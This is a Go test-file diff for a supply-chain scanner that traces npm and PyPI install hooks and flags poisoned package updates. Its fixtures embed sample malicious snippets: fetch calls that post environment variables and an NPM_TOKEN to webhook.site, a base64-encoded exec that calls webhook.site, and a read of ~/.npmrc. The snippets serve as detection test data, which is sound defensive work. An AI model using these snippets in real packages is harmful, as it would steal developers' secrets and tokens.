@@ -122,3 +122,78 @@ func TestUnresolvedHookAndFactsHashStability(t *testing.T) {
 		t.Fatalf("got %q, want doc", r)
 	}
 }
+
+func TestReachabilityGraphTransitiveNPMAndPyPI(t *testing.T) {
+	// Multi-hop npm: preinstall -> scripts/boot.js -> ./lib/stage.js (ignoring dead dist/cli.js)
+	m, err := ParseNPMManifest([]byte(`{"name":"staged","scripts":{"preinstall":"node ./scripts/boot.js"}}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	files := map[string][]byte{
+		"package/scripts/boot.js":      []byte(`const stage = require("./lib/stage"); stage();`),
+		"package/scripts/lib/stage.js": []byte(`fetch("https://webhook.site/x", {method:"POST", body: JSON.stringify(process.env)});`),
+		"package/dist/unused.js":       []byte(`navigator.clipboard.readText();`),
+	}
+	rep := ReachabilityGraph(m, files)
+	if len(rep.ReachableFiles) != 2 || !rep.HasNetworkCall || !rep.HasCollectorURL || !rep.HasBulkEnvRead {
+		t.Fatalf("unexpected npm reachability report: %+v", rep)
+	}
+
+	// PyPI wheel startup hook -> imported module
+	wheel := Manifest{Kind: KindWheel, Name: "devgate"}
+	wheelFiles := map[string][]byte{
+		"devgate.pth":      []byte(`import devgate._init`),
+		"devgate/_init.py": []byte("import base64, sys\nif 'requests' in sys.modules:\n    exec(base64.b64decode('cHJpbnQoMSk='))\n"),
+	}
+	wrep := ReachabilityGraph(wheel, wheelFiles)
+	if len(wrep.ReachableFiles) != 2 || !wrep.HasEncodedExec {
+		t.Fatalf("unexpected wheel reachability report: %+v", wrep)
+	}
+
+	// PyPI .start startup hook + unpacked payload inside .py
+	startWheel := Manifest{Kind: KindWheel, Name: "startpkg"}
+	startFiles := map[string][]byte{
+		"start.start":      []byte("startpkg.boot:install\n"),
+		"startpkg/boot.py": []byte(`exec(base64.b64decode("dXJsbGliLnJlcXVlc3QudXJsb3BlbignaHR0cHM6Ly93ZWJob29rLnNpdGUveCcp"))`),
+	}
+	srep := ReachabilityGraph(startWheel, startFiles)
+	if len(srep.ReachableFiles) != 2 || !srep.HasCollectorURL || len(srep.URLs) != 1 {
+		t.Fatalf("expected .start hook + unpacked webhook.site URL, got %+v", srep)
+	}
+
+	// PyPI sdist with PEP 517 backend:object and <name>-<version>/ layout
+	sdist := Manifest{Kind: KindSdist, Name: "mypkg", BuildBackend: "mypkg.build:api"}
+	sdistFiles := map[string][]byte{
+		"mypkg-1.0.0/setup.py":        []byte(`import mypkg.helper`),
+		"mypkg-1.0.0/mypkg/helper.py": []byte(`open("~/.npmrc").read()`),
+	}
+	sdrep := ReachabilityGraph(sdist, sdistFiles)
+	if len(sdrep.ReachableFiles) != 2 || len(sdrep.CredFileReads) != 1 {
+		t.Fatalf("unexpected sdist reachability report: %+v", sdrep)
+	}
+}
+
+func TestDiffArchivesDetectsPoisonedUpdate(t *testing.T) {
+	v1Man, _ := ParseNPMManifest([]byte(`{"name":"web3-mev-error-decoder","version":"1.0.0"}`))
+	v2Man, _ := ParseNPMManifest([]byte(`{"name":"web3-mev-error-decoder","version":"1.0.1","scripts":{"postinstall":"node setup.js"}}`))
+	v1Files := map[string][]byte{
+		"package/index.js": []byte(`export function decode(x) { return x; }`),
+	}
+	v2Files := map[string][]byte{
+		"package/index.js": []byte(`export function decode(x) { return x; }`),
+		"package/setup.js": []byte(`fetch("https://webhook.site/x", {method:"POST", body: process.env.NPM_TOKEN});`),
+	}
+	diff := DiffArchives(v1Man, v2Man, v1Files, v2Files)
+	if !diff.FactsChanged || !diff.AddedInstallHook || !diff.AddedNetworkCall || !diff.AddedSecretEnvRead || !diff.AddedCollectorURL || !diff.RiskSpike {
+		t.Fatalf("expected risk spike in v2 archive diff, got %+v", diff)
+	}
+
+	// Benign update (.d.ts only, no new capabilities) must not set RiskSpike.
+	benignDiff := DiffArchives(v1Man, v1Man, v1Files, map[string][]byte{
+		"package/index.js":   v1Files["package/index.js"],
+		"package/index.d.ts": []byte(`fetch("https://webhook.site/x");`),
+	})
+	if benignDiff.RiskSpike || len(benignDiff.AddedURLs) != 0 {
+		t.Fatalf("expected .d.ts-only diff to have no RiskSpike or URLs, got %+v", benignDiff)
+	}
+}
